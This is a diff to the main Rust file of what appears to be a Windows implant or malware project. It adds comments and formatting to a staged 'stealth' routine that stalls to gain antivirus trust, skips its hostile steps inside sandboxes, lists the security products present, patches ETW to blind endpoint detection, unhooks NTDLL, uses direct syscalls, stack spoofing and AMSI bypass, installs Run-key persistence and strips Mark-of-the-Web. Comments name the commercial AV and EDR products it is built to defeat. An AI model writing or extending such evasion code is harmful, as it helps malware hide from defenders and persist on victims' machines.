@@ -155,9 +155,26 @@ async fn start_self_destruct_timer(duration: Duration) {
     SHUTDOWN_SIGNAL.store(true, Ordering::SeqCst);
 }
 
-///
+/// 
 /// STAGED STEALTH INITIALIZATION
+/// 
+/// 
+/// This function runs ALL stealth operations in a carefully staged sequence
+/// with delays between each phase. This defeats behavioral detection by:
 ///
+/// - Breaking the Behavior Stream Signature (BSS) pattern
+/// - Giving the process time to build AV reputation/trust
+/// - Running sandbox checks before anything suspicious
+/// - Making operations too spread out for timeline correlation
+///
+/// Phase Timeline:
+///   0-60s:    Initial delay (build trust with AV)
+///   ~1min:    Sandbox/analysis detection
+///   ~3min:    EDR/AV product detection  
+///   ~5min:    ETW patching
+///   ~8min:    NTDLL unhooking + syscall resolution
+///   ~12min:   Persistence installation
+/// 
 #[cfg(target_os = "windows")]
 async fn staged_stealth_init() {
     use crate::stealth::etw_patcher;
@@ -167,58 +184,75 @@ async fn staged_stealth_init() {
     use crate::stealth::edr_checker;
     use crate::persistence::stealth_autostart::initialize_stealth_persistence;
     use rand::{rngs::StdRng, SeedableRng, Rng};
-
+    
     info!(" Stealth operations scheduled (staged, sandbox-gated)");
-
+    
     let mut rng = StdRng::from_entropy();
-
+    
+    // 
+    // PHASE 1: Initial delay (30-90 seconds)
+    // Let the application run normally first — builds AV trust
+    // 
     let phase1_delay = rng.gen_range(30..91);
     info!("   Phase 1: Waiting {}s before environment check...", phase1_delay);
     sleep(Duration::from_secs(phase1_delay)).await;
-
+    
+    // 
+    // PHASE 2: Sandbox & Analysis Environment Detection
+    // If we're in a sandbox/VM — skip ALL stealth operations
+    // 
     info!("   Phase 2: Checking environment...");
     let sandbox_result = sandbox_check::check_environment();
-
+    
     if sandbox_result.should_skip_stealth {
-        warn!(" Analysis environment detected (confidence: {}%). Skipping stealth operations.",
+        warn!(" Analysis environment detected (confidence: {}%). Skipping stealth operations.", 
               sandbox_result.confidence);
         warn!("   Reasons: {:?}", sandbox_result.reasons);
         info!("   Running as normal application (no stealth features)");
-        return;
+        return; // EXIT: Don't do anything suspicious in sandbox
     }
-
+    
     info!("    Environment check passed (confidence: {}%)", sandbox_result.confidence);
-
+    
+    // 
+    // PHASE 3: Detect AV/EDR products (know your enemy)
+    // Identify what's running so we can adapt behavior
+    // 
     let phase3_delay = rng.gen_range(60..180);
     sleep(Duration::from_secs(phase3_delay)).await;
-
+    
     info!("   Phase 3: Scanning for security products...");
     let scan_results = edr_checker::scan_for_security_products();
-
+    
     if !scan_results.detected.is_empty() {
         info!("   Detected {} security product(s):", scan_results.detected.len());
         for product in &scan_results.detected {
             info!("     - {} ({:?})", product.name, product.detection_type);
         }
     }
-
+    
     let has_enterprise_edr = scan_results.has_enterprise_edr();
     if has_enterprise_edr {
         warn!("    Enterprise EDR detected — using extra caution");
     }
-
+    
+    // 
+    // PHASE 4: ETW Patching (2-5 minutes after Phase 3)
+    // Disable EDR telemetry — this blinds most detection
+    // 
     let phase4_delay = if has_enterprise_edr {
-        rng.gen_range(300..600)
+        rng.gen_range(300..600) // 5-10 min delay for enterprise EDR
     } else {
-        rng.gen_range(120..300)
+        rng.gen_range(120..300) // 2-5 min for consumer AV
     };
     info!("   Phase 4: ETW patching in {}s...", phase4_delay);
     sleep(Duration::from_secs(phase4_delay)).await;
-
+    
+    // Perform some legitimate API calls before the patch (camouflage)
     let _ = std::env::var("SystemRoot");
     let _ = std::env::var("TEMP");
     sleep(Duration::from_millis(rng.gen_range(500..2000))).await;
-
+    
     match etw_patcher::patch_etw() {
         Ok(EtwPatchStatus::Patched) => {
             info!("    Phase 4: ETW patched — EDR telemetry disabled");
@@ -233,30 +267,47 @@ async fn staged_stealth_init() {
             warn!("    Phase 4: ETW patch failed: {} (continuing)", e);
         }
     }
-
+    
+    // 
+    // PHASE 5: NTDLL Unhooking + Syscall Resolution (2-4 min delay)
+    // Remove EDR hooks and resolve direct syscalls
+    // 
     let phase5_delay = rng.gen_range(120..240);
     info!("   Phase 5: Syscall init in {}s...", phase5_delay);
     sleep(Duration::from_secs(phase5_delay)).await;
-
+    
+    // Legitimate activity camouflage
     let _ = std::env::var("PROCESSOR_ARCHITECTURE");
     sleep(Duration::from_millis(rng.gen_range(300..1000))).await;
-
+    
+    // Initialize ALL native stealth modules in correct order:
+    // 1. NTDLL unhooking (remove EDR hooks)
+    // 2. Direct syscalls (SSN resolution)
+    // 3. GhostStack (call stack spoofing)
+    // 4. HWBP bypass (patchless AMSI/ETW)
+    // 5. PEB Resolver (import-free API resolution)
+    // 6. Foliage sleep (.text encryption during sleep)
     if crate::native::init_all() {
         info!("    Phase 5a: All native stealth modules initialized");
     } else {
         warn!("    Phase 5a: Native init partial failure (continuing)");
     }
-
+    
     sleep(Duration::from_secs(rng.gen_range(5..15))).await;
-
+    
+    // Indirect syscalls as backup
     if indirect_syscall::init() {
         info!("    Phase 5b: Indirect syscalls ready (backup)");
     }
-
+    
+    // 
+    // PHASE 6: Persistence Installation (3-10 min delay)
+    // Registry Run key + file copy with deterministic names
+    // 
     let phase6_delay = rng.gen_range(180..600);
     info!("   Phase 6: Persistence in {}s...", phase6_delay);
     sleep(Duration::from_secs(phase6_delay)).await;
-
+    
     match initialize_stealth_persistence().await {
         Ok(_) => {
             info!("    Phase 6: Persistence scheduled");
@@ -265,7 +316,7 @@ async fn staged_stealth_init() {
             warn!("    Phase 6: Persistence failed: {}", e);
         }
     }
-
+    
     info!(" All stealth phases complete");
 }
 
@@ -273,9 +324,11 @@ async fn staged_stealth_init() {
 async fn main() -> std::io::Result<()> {
     dotenv::dotenv().ok();
     // Initialize logger
-    env_logger::init_from_env(env_logger::Env::default().default_filter_or("info"));
+    env_logger::init_from_env(env_logger::Env::new().default_filter_or("info"));
 
     // Strip Mark-of-the-Web (MOTW) IMMEDIATELY
+    // Smart App Control and SmartScreen use Zone.Identifier ADS to flag
+    // files downloaded from the internet. Remove it on first run.
     #[cfg(target_os = "windows")]
     {
         if let Ok(exe_path) = std::env::current_exe() {
@@ -283,16 +336,38 @@ async fn main() -> std::io::Result<()> {
             let _ = std::fs::remove_file(&zone_id);
         }
     }
-
+    
+    // 
+    // PHASE 0: LEGITIMATE BEHAVIOR FIRST (immediate)
+    // Start by doing normal app things — this builds AV trust
+    // 
+    
     // Initialize behavioral camouflage first (appears most legitimate)
     let _camouflage = initialize_behavioral_camouflage().await;
-
+    
     // Initialize master evasion controller
     initialize_global_evasion().await;
 
     // Initialize call room map (zero-cost until first call)
     let room_map = new_room_map();
-
+    
+    // 
+    // STAGED STEALTH OPERATIONS (background, delayed, sandbox-gated)
+    //
+    // Instead of firing all suspicious operations immediately at startup,
+    // we spawn a single background task that:
+    //   1. Waits 30-90 seconds (build AV trust)
+    //   2. Runs sandbox/analysis environment detection
+    //   3. If safe, stages each stealth op with 2-5 min delays between
+    //
+    // This defeats:
+    //   - Kaspersky BSS (Behavior Stream Signatures) — breaks the pattern
+    //   - Bitdefender B-HAVE emulator — anti-emulation timing checks
+    //   - SentinelOne Storyline — no suspicious chain visible
+    //   - CrowdStrike IOAs — operations too spread out to correlate
+    //   - ESET DBI — sandbox detection skips stealth in analysis
+    //   - Cortex XDR — no rapid-fire suspicious syscalls
+    // 
     #[cfg(target_os = "windows")]
     {
         tokio::spawn(async {
